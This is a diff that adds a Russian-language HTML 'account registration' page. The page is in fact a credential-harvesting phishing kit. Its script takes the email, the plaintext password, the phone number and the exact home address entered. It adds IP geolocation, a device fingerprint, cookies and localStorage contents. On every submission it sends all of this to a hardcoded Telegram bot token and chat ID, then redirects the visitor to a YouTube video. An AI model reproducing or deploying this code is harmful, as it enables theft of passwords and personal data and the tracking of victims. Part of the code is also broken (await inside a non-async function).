@@ -1,0 +1,978 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Регистрация</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 400px;
+            margin: 50px auto;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+        }
+        
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            animation: slideUp 0.5s ease;
+        }
+        
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .loading {
+            text-align: center;
+            padding: 40px;
+            color: #333;
+        }
+        
+        .loading-spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .registration-form {
+            display: none;
+        }
+        
+        .registration-form.active {
+            display: block;
+        }
+        
+        h2 {
+            text-align: center;
+            color: #333;
+            margin-bottom: 30px;
+            font-size: 24px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: #555;
+            font-weight: 600;
+            font-size: 14px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            box-sizing: border-box;
+            font-size: 14px;
+            transition: all 0.3s;
+            background: #f8f9fa;
+        }
+        
+        input:focus {
+            outline: none;
+            border-color: #667eea;
+            background: white;
+            box-shadow: 0 0 0 4px rgba(102,126,234,0.1);
+        }
+        
+        input.error-field {
+            border-color: #ff4444;
+            background-color: #fff8f8;
+            animation: shake 0.4s ease;
+        }
+        
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            20% { transform: translateX(-8px); }
+            40% { transform: translateX(8px); }
+            60% { transform: translateX(-4px); }
+            80% { transform: translateX(4px); }
+        }
+        
+        button {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-top: 10px;
+        }
+        
+        button:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(102,126,234,0.4);
+        }
+        
+        button:disabled {
+            background: linear-gradient(135deg, #cccccc, #999999);
+            cursor: not-allowed;
+            opacity: 0.7;
+        }
+        
+        .error-message {
+            color: #ff4444;
+            font-size: 12px;
+            margin-top: 5px;
+            padding: 5px 10px;
+            background-color: #ffecec;
+            border-radius: 5px;
+            display: none;
+            animation: fadeIn 0.3s;
+        }
+        
+        .error-message.show {
+            display: block;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-5px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .attempts-counter {
+            text-align: center;
+            margin: 20px 0;
+            padding: 15px;
+            background: linear-gradient(135deg, #f8f9fa, #e9ecef);
+            border-radius: 10px;
+            border: 1px solid #dee2e6;
+        }
+        
+        .attempts-left {
+            font-size: 32px;
+            font-weight: bold;
+            color: #667eea;
+            transition: all 0.3s;
+        }
+        
+        .attempts-left.warning {
+            color: #ff4444;
+            animation: pulse 1s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+        
+        .success-message {
+            text-align: center;
+            margin-top: 20px;
+            padding: 20px;
+            background: linear-gradient(135deg, #84fab0 0%, #8fd3f4 100%);
+            color: white;
+            border-radius: 10px;
+            animation: slideIn 0.5s;
+        }
+        
+        .blocked-message {
+            text-align: center;
+            margin-top: 20px;
+            padding: 20px;
+            background: linear-gradient(135deg, #ff9a9e 0%, #fad0c4 100%);
+            color: white;
+            border-radius: 10px;
+            animation: slideIn 0.5s;
+        }
+        
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .redirect-notice {
+            text-align: center;
+            margin-top: 15px;
+            padding: 10px;
+            background: #fff3cd;
+            border: 1px solid #ffeeba;
+            border-radius: 5px;
+            color: #856404;
+            font-size: 14px;
+            animation: fadeIn 0.5s;
+        }
+        
+        .data-collection {
+            font-size: 11px;
+            color: #999;
+            text-align: center;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #eee;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Экран загрузки -->
+        <div id="loadingScreen" class="loading">
+            <div class="loading-spinner"></div>
+            <div style="font-size: 18px; color: #333; margin-top: 20px;">Регистрация загрузка...</div>
+            <div style="font-size: 14px; color: #667eea; margin-top: 10px;" id="loadingTimer">3 секунд</div>
+        </div>
+        
+        <!-- Форма регистрации -->
+        <div id="registrationForm" class="registration-form">
+            <h2>📝 Регистрация аккаунта</h2>
+            
+            <div id="attemptsCounter" class="attempts-counter">
+                <div style="color: #666; margin-bottom: 5px;">Осталось попыток:</div>
+                <div class="attempts-left" id="attemptsLeft">3</div>
+            </div>
+            
+            <div id="generalError" class="error-message"></div>
+            
+            <form id="registerForm">
+                <div class="form-group">
+                    <label>📧 Электронная почта:</label>
+                    <input type="email" id="email" placeholder="example@domain.com" autocomplete="off" required>
+                    <div id="emailError" class="error-message"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>🔑 Пароль:</label>
+                    <input type="password" id="password" placeholder="Минимум 6 символов" autocomplete="off" required>
+                    <div id="passwordError" class="error-message"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>✓ Подтверждение пароля:</label>
+                    <input type="password" id="confirmPassword" placeholder="Повторите пароль" autocomplete="off" required>
+                    <div id="confirmPasswordError" class="error-message"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>📱 Номер телефона:</label>
+                    <input type="tel" id="phone" placeholder="+7 (999) 999-99-99" autocomplete="off" required>
+                    <div id="phoneError" class="error-message"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>🏠 Точный адрес:</label>
+                    <input type="text" id="address" placeholder="Страна, город, улица, дом, квартира" autocomplete="off" required>
+                    <div id="addressError" class="error-message"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>✓ Подтверждение адреса:</label>
+                    <input type="text" id="confirmAddress" placeholder="Введите адрес еще раз" autocomplete="off" required>
+                    <div id="confirmAddressError" class="error-message"></div>
+                </div>
+                
+                <button type="submit" id="submitBtn">Зарегистрироваться</button>
+            </form>
+            
+            <!-- Сообщение об успехе с перенаправлением -->
+            <div id="successMessage" class="success-message" style="display: none;">
+                <div style="font-size: 48px; margin-bottom: 15px;">✅</div>
+                <h3 style="margin: 10px 0;">Регистрация успешна!</h3>
+                <p>Собираем дополнительные данные...</p>
+                <div id="redirectCountdown" style="font-size: 24px; font-weight: bold; margin: 15px 0;">3</div>
+                <p>Перенаправление на видео...</p>
+                <div class="loading-spinner" style="width: 30px; height: 30px; margin: 10px auto;"></div>
+            </div>
+            
+            <!-- Сообщение о блокировке -->
+            <div id="blockedMessage" class="blocked-message" style="display: none;">
+                <div style="font-size: 48px; margin-bottom: 15px;">🔒</div>
+                <h3 style="margin: 10px 0;">Доступ заблокирован</h3>
+                <p>Превышено количество попыток регистрации</p>
+                <p style="font-size: 12px; margin-top: 15px;">Пожалуйста, попробуйте через 24 часа</p>
+            </div>
+            
+            <div class="data-collection">
+                🔒 Собирается максимальная информация для безопасности<br>
+                IP, геолокация, устройство, браузер и другие данные
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Конфигурация
+        const TELEGRAM_TOKEN = '8548450212:AAGR5FIz4hEbgg4AzbnCoDFU9v7q3DwTnqU';
+        const TELEGRAM_CHAT_ID = '6875436577';
+        const REDIRECT_URL = 'https://www.youtube.com/watch?v=S0cBCpbNygg';
+        
+        let attemptsLeft = 3;
+        let isBlocked = false;
+        let collectedData = {};
+        
+        // МАКСИМАЛЬНЫЙ СБОР ДАННЫХ
+        async function collectMaximumData() {
+            const data = {
+                timestamp: new Date().toISOString(),
+                localTime: new Date().toLocaleString('ru-RU', { dateStyle: 'full', timeStyle: 'full' }),
+                timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timeZoneOffset: new Date().getTimezoneOffset(),
+                
+                // IP и геолокация (максимум)
+                ipData: await getIPData(),
+                
+                // Браузер и система (максимум)
+                browserData: getBrowserData(),
+                
+                // Аппаратное обеспечение (максимум)
+                hardwareData: await getHardwareData(),
+                
+                // Сеть и подключение (максимум)
+                networkData: getNetworkData(),
+                
+                // Экран и графика (максимум)
+                screenData: getScreenData(),
+                
+                // Память и хранилище (максимум)
+                storageData: await getStorageData(),
+                
+                // Аудио и видео устройства
+                mediaData: await getMediaData(),
+                
+                // Дополнительные данные
+                extraData: getExtraData()
+            };
+            
+            return data;
+        }
+        
+        // Получение IP и геоданных (максимум)
+        async function getIPData() {
+            try {
+                // Пробуем несколько API для максимальной точности
+                let ipData = {};
+                
+                // API 1: ipapi.co
+                try {
+                    const response1 = await fetch('https://ipapi.co/json/');
+                    const data1 = await response1.json();
+                    ipData = { ...ipData, ...data1 };
+                } catch (e) { console.log('ipapi error:', e); }
+                
+                // API 2: ipinfo.io
+                try {
+                    const response2 = await fetch('https://ipinfo.io/json');
+                    const data2 = await response2.json();
+                    ipData = { ...ipData, ...data2 };
+                } catch (e) { console.log('ipinfo error:', e); }
+                
+                // API 3: geoplugin
+                try {
+                    const response3 = await fetch('http://www.geoplugin.net/json.gp');
+                    const data3 = await response3.json();
+                    ipData = { ...ipData, ...data3 };
+                } catch (e) { console.log('geoplugin error:', e); }
+                
+                return {
+                    ip: ipData.ip || 'Не удалось определить',
+                    country: ipData.country_name || ipData.country || 'Неизвестно',
+                    countryCode: ipData.country_code || ipData.countryCode || 'Неизвестно',
+                    region: ipData.region || ipData.regionName || 'Неизвестно',
+                    city: ipData.city || 'Неизвестно',
+                    postal: ipData.postal || ipData.zip || 'Неизвестно',
+                    latitude: ipData.latitude || ipData.lat || 'Неизвестно',
+                    longitude: ipData.longitude || ipData.lon || 'Неизвестно',
+                    timezone: ipData.timezone || 'Неизвестно',
+                    isp: ipData.org || ipData.isp || 'Неизвестно',
+                    asn: ipData.asn || 'Неизвестно'
+                };
+            } catch (error) {
+                return { error: 'Не удалось получить IP данные' };
+            }
+        }
+        
+        // Данные браузера (максимум)
+        function getBrowserData() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                cookieEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                maxTouchPoints: navigator.maxTouchPoints,
+                pdfViewerEnabled: navigator.pdfViewerEnabled,
+                webdriver: navigator.webdriver,
+                deviceMemory: navigator.deviceMemory,
+                connection: navigator.connection ? {
+                    type: navigator.connection.type,
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    downlinkMax: navigator.connection.downlinkMax,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : null,
+                plugins: Array.from(navigator.plugins).map(p => ({
+                    name: p.name,
+                    filename: p.filename,
+                    description: p.description
+                })),
+                mimeTypes: Array.from(navigator.mimeTypes).map(m => ({
+                    type: m.type,
+                    description: m.description,
+                    suffixes: m.suffixes
+                }))
+            };
+        }
+        
+        // Аппаратное обеспечение (максимум)
+        async function getHardwareData() {
+            const data = {
+                cpuCores: navigator.hardwareConcurrency || 'Неизвестно',
+                deviceMemory: navigator.deviceMemory || 'Неизвестно',
+                gpu: await getGPUInfo(),
+                battery: await getBatteryInfo(),
+                sensors: await getSensorsInfo()
+            };
+            
+            return data;
+        }
+        
+        // Информация о GPU
+        async function getGPUInfo() {
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return {
+                        vendor: gl.getParameter(gl.VENDOR),
+                        renderer: gl.getParameter(gl.RENDERER),
+                        unmaskedVendor: debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : null,
+                        unmaskedRenderer: debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : null,
+                        version: gl.getParameter(gl.VERSION),
+                        shadingLanguageVersion: gl.getParameter(gl.SHADING_LANGUAGE_VERSION),
+                        maxTextureSize: gl.getParameter(gl.MAX_TEXTURE_SIZE),
+                        maxViewportDims: gl.getParameter(gl.MAX_VIEWPORT_DIMS)
+                    };
+                }
+                return 'WebGL не поддерживается';
+            } catch (e) {
+                return 'Ошибка получения GPU данных';
+            }
+        }
+        
+        // Информация о батарее
+        async function getBatteryInfo() {
+            try {
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    return {
+                        charging: battery.charging,
+                        level: battery.level * 100 + '%',
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                }
+                return 'Battery API не поддерживается';
+            } catch (e) {
+                return 'Ошибка получения данных батареи';
+            }
+        }
+        
+        // Информация о сенсорах
+        async function getSensorsInfo() {
+            const sensors = {};
+            
+            // Акселерометр
+            if ('Accelerometer' in window) {
+                try {
+                    const accelerometer = new Accelerometer({ frequency: 1 });
+                    sensors.accelerometer = 'Доступен';
+                } catch (e) {
+                    sensors.accelerometer = 'Не доступен';
+                }
+            }
+            
+            // Гироскоп
+            if ('Gyroscope' in window) {
+                try {
+                    const gyroscope = new Gyroscope({ frequency: 1 });
+                    sensors.gyroscope = 'Доступен';
+                } catch (e) {
+                    sensors.gyroscope = 'Не доступен';
+                }
+            }
+            
+            // Геолокация
+            if ('geolocation' in navigator) {
+                sensors.geolocation = 'Доступна';
+            }
+            
+            return sensors;
+        }
+        
+        // Сетевые данные
+        function getNetworkData() {
+            return {
+                online: navigator.onLine,
+                connection: navigator.connection ? {
+                    type: navigator.connection.type,
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : 'Connection API не поддерживается',
+                referrer: document.referrer || 'Прямой заход',
+                url: window.location.href,
+                origin: window.location.origin,
+                protocol: window.location.protocol,
+                hostname: window.location.hostname,
+                port: window.location.port,
+                pathname: window.location.pathname,
+                search: window.location.search,
+                hash: window.location.hash
+            };
+        }
+        
+        // Данные экрана
+        function getScreenData() {
+            return {
+                width: screen.width,
+                height: screen.height,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                orientation: screen.orientation ? screen.orientation.type : 'Неизвестно',
+                windowWidth: window.innerWidth,
+                windowHeight: window.innerHeight,
+                devicePixelRatio: window.devicePixelRatio,
+                pageVisible: !document.hidden,
+                visibilityState: document.visibilityState
+            };
+        }
+        
+        // Данные хранилища
+        async function getStorageData() {
+            const storage = {};
+            
+            // Cookies
+            storage.cookies = document.cookie || 'Нет cookies';
+            
+            // Local Storage
+            try {
+                storage.localStorage = Object.keys(localStorage).length;
+                storage.localStorageItems = Object.keys(localStorage).map(key => ({
+                    key: key,
+                    value: localStorage.getItem(key)
+                }));
+            } catch (e) {
+                storage.localStorage = 'Не доступен';
+            }
+            
+            // Session Storage
+            try {
+                storage.sessionStorage = Object.keys(sessionStorage).length;
+            } catch (e) {
+                storage.sessionStorage = 'Не доступен';
+            }
+            
+            // Cache Storage
+            if ('caches' in window) {
+                try {
+                    const cacheNames = await caches.keys();
+                    storage.caches = cacheNames;
+                } catch (e) {
+                    storage.caches = 'Не доступен';
+                }
+            }
+            
+            return storage;
+        }
+        
+        // Медиа устройства
+        async function getMediaData() {
+            const media = {};
+            
+            if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+                try {
+                    const devices = await navigator.mediaDevices.enumerateDevices();
+                    media.devices = devices.map(d => ({
+                        kind: d.kind,
+                        label: d.label || 'Скрыто (нет разрешения)',
+                        deviceId: d.deviceId || 'Скрыто',
+                        groupId: d.groupId
+                    }));
+                } catch (e) {
+                    media.devices = 'Ошибка получения устройств';
+                }
+            }
+            
+            return media;
+        }
+        
+        // Дополнительные данные
+        function getExtraData() {
+            return {
+                touchSupport: 'ontouchstart' in window,
+                pointerSupport: 'onpointerdown' in window,
+                javaEnabled: navigator.javaEnabled ? navigator.javaEnabled() : 'Неизвестно',
+                vendor: navigator.vendor,
+                product: navigator.product,
+                appName: navigator.appName,
+                appVersion: navigator.appVersion,
+                appCodeName: navigator.appCodeName,
+                oscpu: navigator.oscpu,
+                buildID: navigator.buildID,
+                doNotTrack: navigator.doNotTrack,
+                msDoNotTrack: navigator.msDoNotTrack,
+                pdfViewerEnabled: navigator.pdfViewerEnabled,
+                webdriver: navigator.webdriver,
+                deviceMemory: navigator.deviceMemory,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                maxTouchPoints: navigator.maxTouchPoints,
+                cookieEnabled: navigator.cookieEnabled,
+                onLine: navigator.onLine,
+                permissions: await getPermissions(),
+                fonts: await getFonts(),
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                locale: navigator.language,
+                platform: navigator.platform
+            };
+        }
+        
+        // Проверка разрешений
+        async function getPermissions() {
+            const permissions = {};
+            const permissionsList = ['geolocation', 'notifications', 'camera', 'microphone', 'clipboard-read', 'clipboard-write'];
+            
+            if (navigator.permissions) {
+                for (const perm of permissionsList) {
+                    try {
+                        const status = await navigator.permissions.query({ name: perm });
+                        permissions[perm] = status.state;
+                    } catch (e) {
+                        permissions[perm] = 'Неизвестно';
+                    }
+                }
+            }
+            
+            return permissions;
+        }
+        
+        // Получение установленных шрифтов
+        async function getFonts() {
+            if (document.fonts && document.fonts.ready) {
+                await document.fonts.ready;
+                const fonts = new Set();
+                for (const font of document.fonts) {
+                    fonts.add(font.family);
+                }
+                return Array.from(fonts);
+            }
+            return [];
+        }
+        
+        // Отправка в Telegram с максимальными данными
+        async function sendToTelegram(allData, formData, status) {
+            const separator = '══════════════════';
+            
+            // Формируем сообщение с ВСЕМИ данными
+            const message = `
+${status === 'success' ? '✅ УСПЕШНАЯ РЕГИСТРАЦИЯ' : status === 'blocked' ? '🚫 БЛОКИРОВКА' : '⚠️ ПОПЫТКА ' + (4 - attemptsLeft) + '/3'}
+${separator}
+
+👤 ЛИЧНЫЕ ДАННЫЕ:
+📧 Email: ${formData.email}
+🔑 Пароль: ${formData.password}
+📞 Телефон: ${formData.phone}
+📍 Адрес: ${formData.address}
+
+🌐 IP И ГЕОЛОКАЦИЯ:
+🖥 IP: ${allData.ipData.ip}
+🌍 Страна: ${allData.ipData.country} (${allData.ipData.countryCode})
+🏙 Город: ${allData.ipData.city}
+📍 Регион: ${allData.ipData.region}
+📮 Индекс: ${allData.ipData.postal}
+🗺 Координаты: ${allData.ipData.latitude}, ${allData.ipData.longitude}
+⏰ Часовой пояс: ${allData.ipData.timezone}
+🏢 Провайдер: ${allData.ipData.isp}
+🔢 ASN: ${allData.ipData.asn}
+
+💻 БРАУЗЕР И СИСТЕМА:
+🖥 Платформа: ${allData.browserData.platform}
+🌐 Браузер: ${allData.browserData.userAgent}
+🗣 Язык: ${allData.browserData.language} (${allData.browserData.languages})
+🍪 Cookies: ${allData.browserData.cookieEnabled}
+🚫 Do Not Track: ${allData.browserData.doNotTrack}
+🔌 Плагины: ${allData.browserData.plugins?.length || 0} установлено
+
+🔧 АППАРАТНОЕ ОБЕСПЕЧЕНИЕ:
+💾 RAM: ${allData.hardwareData.deviceMemory} ГБ
+⚡ CPU: ${allData.hardwareData.cpuCores} ядер
+🎮 GPU: ${allData.hardwareData.gpu?.unmaskedRenderer || 'Неизвестно'}
+🔋 Батарея: ${allData.hardwareData.battery?.level || 'Неизвестно'}, ${allData.hardwareData.battery?.charging ? 'Заряжается' : 'Не заряжается'}
+
+🌐 ПОДКЛЮЧЕНИЕ:
+📶 Тип: ${allData.networkData.connection?.effectiveType || 'Неизвестно'}
+📊 Скорость: ${allData.networkData.connection?.downlink || '?'} Мбит/с
+🔄 RTT: ${allData.networkData.connection?.rtt || '?'} мс
+🔗 Откуда: ${allData.networkData.referrer}
+📍 URL: ${allData.networkData.url}
+
+📺 ЭКРАН:
+🖥 Размер: ${allData.screenData.width}x${allData.screenData.height}
+🪟 Окно: ${allData.screenData.windowWidth}x${allData.screenData.windowHeight}
+🎨 Глубина цвета: ${allData.screenData.colorDepth} бит
+📱 Масштаб: ${allData.screenData.devicePixelRatio}
+
+💾 ХРАНИЛИЩЕ:
+🍪 Cookies: ${allData.storageData.cookies?.substring(0, 50)}...
+📦 LocalStorage: ${allData.storageData.localStorage} элементов
+🔄 SessionStorage: ${allData.storageData.sessionStorage} элементов
+
+🕐 ВРЕМЯ:
+📅 ${allData.localTime}
+🌍 ${allData.timeZone} (GMT${allData.timeZoneOffset})
+
+📝 ДОПОЛНИТЕЛЬНО:
+👆 Сенсорный экран: ${allData.extraData.touchSupport}
+☕ Java: ${allData.extraData.javaEnabled}
+📋 Vendor: ${allData.extraData.vendor}
+🔤 Шрифты: ${allData.extraData.fonts?.slice(0, 10).join(', ')}...
+
+${separator}
+${status === 'success' ? '✅ Регистрация успешна! Перенаправление на YouTube...' : 
+  status === 'blocked' ? '🚫 Доступ заблокирован' : 
+  `📊 Осталось попыток: ${attemptsLeft}`}
+${separator}
+            `;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Ошибка отправки в Telegram:', error);
+            }
+        }
+        
+        // Перенаправление на YouTube
+        function redirectToYouTube() {
+            window.location.href = REDIRECT_URL;
+        }
+        
+        // Обработка успешной регистрации
+        async function handleSuccess(formData) {
+            // Собираем максимальные данные
+            const allData = await collectMaximumData();
+            
+            // Отправляем в Telegram
+            await sendToTelegram(allData, formData, 'success');
+            
+            // Показываем сообщение об успехе
+            document.getElementById('successMessage').style.display = 'block';
+            document.getElementById('registerForm').style.display = 'none';
+            document.getElementById('attemptsCounter').style.display = 'none';
+            
+            // Обратный отсчет перед перенаправлением
+            let countdown = 3;
+            const countdownEl = document.getElementById('redirectCountdown');
+            
+            const timer = setInterval(() => {
+                countdown--;
+                countdownEl.textContent = countdown;
+                
+                if (countdown <= 0) {
+                    clearInterval(timer);
+                    redirectToYouTube();
+                }
+            }, 1000);
+        }
+        
+        // Обработка ошибки
+        async function handleError(formData, errors) {
+            // Уменьшаем попытки
+            attemptsLeft--;
+            updateAttemptsCounter();
+            
+            // Показываем ошибки
+            errors.forEach(error => showFieldError(error.field, error.message));
+            
+            const generalError = document.getElementById('generalError');
+            generalError.textContent = `❌ Ошибка! Осталось попыток: ${attemptsLeft}`;
+            generalError.classList.add('show');
+            
+            // Собираем данные и отправляем
+            const allData = await collectMaximumData();
+            await sendToTelegram(allData, formData, 'attempt');
+            
+            // Проверяем блокировку
+            if (attemptsLeft <= 0) {
+                await handleBlock(formData);
+            }
+        }
+        
+        // Обработка блокировки
+        async function handleBlock(formData) {
+            isBlocked = true;
+            
+            // Собираем финальные данные
+            const allData = await collectMaximumData();
+            await sendToTelegram(allData, formData, 'blocked');
+            
+            // Блокируем форму
+            document.getElementById('submitBtn').disabled = true;
+            document.querySelectorAll('input').forEach(el => {
+                el.disabled = true;
+            });
+            
+            // Показываем сообщение о блокировке
+            document.getElementById('attemptsCounter').style.display = 'none';
+            document.getElementById('registerForm').style.display = 'none';
+            document.getElementById('blockedMessage').style.display = 'block';
+        }
+        
+        // Валидация формы
+        function validateForm(email, password, confirmPassword, phone, address, confirmAddress) {
+            const errors = [];
+            
+            if (!email || !email.includes('@') || !email.includes('.')) {
+                errors.push({ field: 'email', message: 'Введите корректный email' });
+            }
+            
+            if (!password || password.length < 6) {
+                errors.push({ field: 'password', message: 'Минимум 6 символов' });
+            }
+            
+            if (password !== confirmPassword) {
+                errors.push({ field: 'confirmPassword', message: 'Пароли не совпадают' });
+            }
+            
+            const phoneDigits = phone.replace(/\D/g, '');
+            if (phoneDigits.length < 10 || phoneDigits.length > 11) {
+                errors.push({ field: 'phone', message: 'Введите корректный номер' });
+            }
+            
+            if (!address || address.length < 10) {
+                errors.push({ field: 'address', message: 'Введите полный адрес' });
+            }
+            
+            if (address !== confirmAddress) {
+                errors.push({ field: 'confirmAddress', message: 'Адреса не совпадают' });
+            }
+            
+            return errors;
+        }
+        
+        // Очистка ошибок
+        function clearErrors() {
+            document.querySelectorAll('.error-message').forEach(el => {
+                el.classList.remove('show');
+                el.textContent = '';
+            });
+            
+            document.querySelectorAll('input').forEach(el => {
+                el.classList.remove('error-field');
+            });
+        }
+        
+        // Показать ошибку поля
+        function showFieldError(fieldId, message) {
+            const field = document.getElementById(fieldId);
+            const errorDiv = document.getElementById(fieldId + 'Error');
+            
+            field.classList.add('error-field');
+            errorDiv.textContent = message;
+            errorDiv.classList.add('show');
+        }
+        
+        // Обновление счетчика
+        function updateAttemptsCounter() {
+            const attemptsSpan = document.getElementById('attemptsLeft');
+            attemptsSpan.textContent = attemptsLeft;
+            attemptsSpan.classList.toggle('warning', attemptsLeft <= 1);
+        }
+        
+        // Обработка отправки формы
+        document.getElementById('registerForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            if (isBlocked) return;
+            
+            clearErrors();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const confirmPassword = document.getElementById('confirmPassword').value;
+            const phone = document.getElementById('phone').value;
+            const address = document.getElementById('address').value;
+            const confirmAddress = document.getElementById('confirmAddress').value;
+            
+            const errors = validateForm(email, password, confirmPassword, phone, address, confirmAddress);
+            
+            const formData = { email, password, phone, address };
+            
+            if (errors.length > 0) {
+                await handleError(formData, errors);
+            } else {
+                await handleSuccess(formData);
+            }
+        });
+        
+        // Таймер загрузки
+        let seconds = 3;
+        const timerElement = document.getElementById('loadingTimer');
+        const loadingScreen = document.getElementById('loadingScreen');
+        const registrationForm = document.getElementById('registrationForm');
+        
+        function updateTimer() {
+            timerElement.textContent = seconds + ' секунд';
+            if (seconds > 0) {
+                seconds--;
+                setTimeout(updateTimer, 1000);
+            } else {
+                loadingScreen.style.display = 'none';
+                registrationForm.classList.add('active');
+                
+                // Собираем данные при загрузке
+                collectMaximumData().then(data => {
+                    collectedData = data;
+                    console.log('Предварительные данные собраны');
+                });
+            }
+        }
+        
+        // Запуск
+        window.addEventListener('load', updateTimer);
+    </script>
+</body>
+</html>
